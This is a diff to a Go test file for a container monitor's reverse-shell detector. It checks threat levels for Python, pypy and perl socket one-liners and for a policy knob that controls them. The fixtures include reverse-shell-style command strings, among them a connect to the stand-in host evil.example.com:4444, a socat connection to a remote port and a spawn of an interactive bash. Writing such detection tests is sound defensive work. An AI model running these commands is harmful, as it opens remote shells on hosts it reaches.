@@ -595,11 +595,16 @@ func argvProcess(name string, argv ...string) Process {
 // snapshotWith builds a minimal MonitorSnapshot carrying a single process with
 // the given command line, so Analyze() runs the reverse-shell path over it.
 func snapshotWith(command string) MonitorSnapshot {
+	return snapshotWithProcess(Process{PID: 4242, User: "1000", Command: command})
+}
+
+// snapshotWithProcess builds the same snapshot for one process given whole.
+func snapshotWithProcess(p Process) MonitorSnapshot {
 	return MonitorSnapshot{
 		Timestamp: time.Unix(0, 0),
 		Processes: ProcessStats{
 			Available: true,
-			Processes: []Process{{PID: 4242, User: "1000", Command: command}},
+			Processes: []Process{p},
 		},
 	}
 }
@@ -625,6 +630,77 @@ func TestReverseShellLoopbackLevels(t *testing.T) {
 	remote := reverseShellThreats(d.Analyze(snapshotWith(`socat - TCP:10.0.0.1:4444`)))
 	if len(remote) != 1 || remote[0].Level != ThreatLevelCritical {
 		t.Errorf("remote socat must stay CRITICAL, got %+v", remote)
+	}
+}
+
+// TestReverseShellPythonLoopbackLevels verifies the level a Python one-liner
+// gets through Analyze: one that shows loopback addresses only is HIGH, so the
+// container is paused instead of killed, while a remote address, a wildcard
+// bind or no address at all stays CRITICAL. The #842 knob still owns the
+// one-liner class: it can lower it below HIGH, and "off" drops it, but the
+// socket indicator is never silenced.
+func TestReverseShellPythonLoopbackLevels(t *testing.T) {
+	const (
+		loopback  = `python3 -c import socket; s=socket.socket(); s.connect(("127.0.0.1",8000))`
+		oneLiner  = `python3 -c import socket; print(connect("127.0.0.1",8000))`
+		versioned = `python3.12 -c import socket; s=socket.socket(); s.connect(("127.0.0.1",8000))`
+		remote    = `python3 -c import socket; s=socket.socket(); s.connect(("10.0.0.1",4444))`
+		noAddr    = `python3 -c import socket; s=socket.socket(); s.connect((h,p))`
+		mixed     = `python3 -c import socket; s=socket.socket(); s.connect(("127.0.0.1",8000)); r.connect(("evil.example.com",4444))`
+		wildcard  = `python3 -c import socket; s=socket.socket(); s.bind(("",8000))`
+	)
+	d := NewDetector(0, 0)
+	one := func(snap MonitorSnapshot) []ThreatEvent {
+		t.Helper()
+		got := reverseShellThreats(d.Analyze(snap))
+		if len(got) != 1 {
+			t.Fatalf("got %d reverse-shell events, want 1", len(got))
+		}
+		return got
+	}
+	for _, tc := range []struct {
+		id   string
+		snap MonitorSnapshot
+		want ThreatLevel
+	}{
+		{"loopback socket", snapshotWith(loopback), ThreatLevelHigh},
+		{"loopback one-liner", snapshotWith(oneLiner), ThreatLevelHigh},
+		{"versioned interpreter", snapshotWith(versioned), ThreatLevelHigh},
+		{"python in a shell payload", snapshotWithProcess(argvProcess("sh", "sh", "-c",
+			`python3 -c "import socket; s=socket.socket(); s.connect(('127.0.0.1',8000))"`)), ThreatLevelHigh},
+		{"pypy one-liner", snapshotWith(`pypy -c import socket; s=socket.socket(); s.connect(('127.0.0.1',8000))`), ThreatLevelHigh},
+		{"remote address", snapshotWith(remote), ThreatLevelCritical},
+		{"no address", snapshotWith(noAddr), ThreatLevelCritical},
+		{"loopback and remote", snapshotWith(mixed), ThreatLevelCritical},
+		{"wildcard bind", snapshotWith(wildcard), ThreatLevelCritical},
+		// The lower level belongs to a Python pattern only: a one-liner that
+		// also carries another unambiguous indicator is matched as that
+		// indicator, so it keeps CRITICAL.
+		{"python one-liner with an interactive shell", snapshotWith(
+			`python3 -c "import socket; s=socket.socket(); s.connect(('127.0.0.1',8000)); os.system('bash -i')"`), ThreatLevelCritical},
+		// And to inline Python code only: a one-liner for another interpreter
+		// that names the Python socket API is not the Python false alarm, so a
+		// loopback address in it keeps CRITICAL.
+		{"a python API named by another interpreter", snapshotWith(
+			`perl -e use Socket; socket.socket("127.0.0.1",8000)`), ThreatLevelCritical},
+	} {
+		if got := one(tc.snap)[0].Level; got != tc.want {
+			t.Errorf("%s: level = %s, want %s", tc.id, got, tc.want)
+		}
+	}
+	warn := NewDetector(0, 0).WithReverseShellOneLinerPolicy("warn")
+	if got := reverseShellThreats(warn.Analyze(snapshotWith(oneLiner))); len(got) != 1 || got[0].Level != ThreatLevelWarning {
+		t.Errorf("warn policy, one-liner: got %+v, want one WARNING", got)
+	}
+	if got := reverseShellThreats(warn.Analyze(snapshotWith(loopback))); len(got) != 1 || got[0].Level != ThreatLevelHigh {
+		t.Errorf("warn policy, socket indicator: got %+v, want one HIGH", got)
+	}
+	off := NewDetector(0, 0).WithReverseShellOneLinerPolicy("off")
+	if got := reverseShellThreats(off.Analyze(snapshotWith(oneLiner))); len(got) != 0 {
+		t.Errorf("off policy, one-liner: got %+v, want no event", got)
+	}
+	if got := reverseShellThreats(off.Analyze(snapshotWith(loopback))); len(got) != 1 || got[0].Level != ThreatLevelHigh {
+		t.Errorf("off policy, socket indicator: got %+v, want one HIGH", got)
 	}
 }
 
